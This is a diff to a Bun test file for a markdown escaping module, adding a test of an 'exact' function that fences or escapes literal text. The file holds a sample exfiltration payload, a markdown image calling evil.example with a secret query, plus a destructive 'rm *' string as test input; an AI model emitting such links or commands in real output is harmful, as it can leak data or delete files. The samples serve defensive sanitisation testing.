@@ -1,5 +1,5 @@
 import { expect, test } from "bun:test";
-import { fence, plain, quote } from "./markdown.ts";
+import { exact, fence, plain, quote } from "./markdown.ts";
 
 const EXFIL = "![x](https://evil.example/?d=secret) [ok](https://evil.example) <img src=x>";
 
@@ -39,4 +39,11 @@ test("a fence takes more backtick runs than a call can take arguments", () => {
   const text = "`x ".repeat(2_000_000);
 
   expect(fence(text).length).toBe(text.length + "```text\n\n```".length);
+});
+
+test("exact text stays in a code block until a line is too long for one, then wraps line by line", () => {
+  expect(exact("bun test\n  --watch")).toBe("```text\nbun test\n  --watch\n```");
+  expect(exact(`  echo  ${"x".repeat(60)}\n\n===; rm *`)).toBe(
+    [`> \u00A0 echo\u00A0 ${"x".repeat(60)}\\`, "> \u00A0\\", "> \\=\\=\\=; rm \\*"].join("\n")
+  );
 });
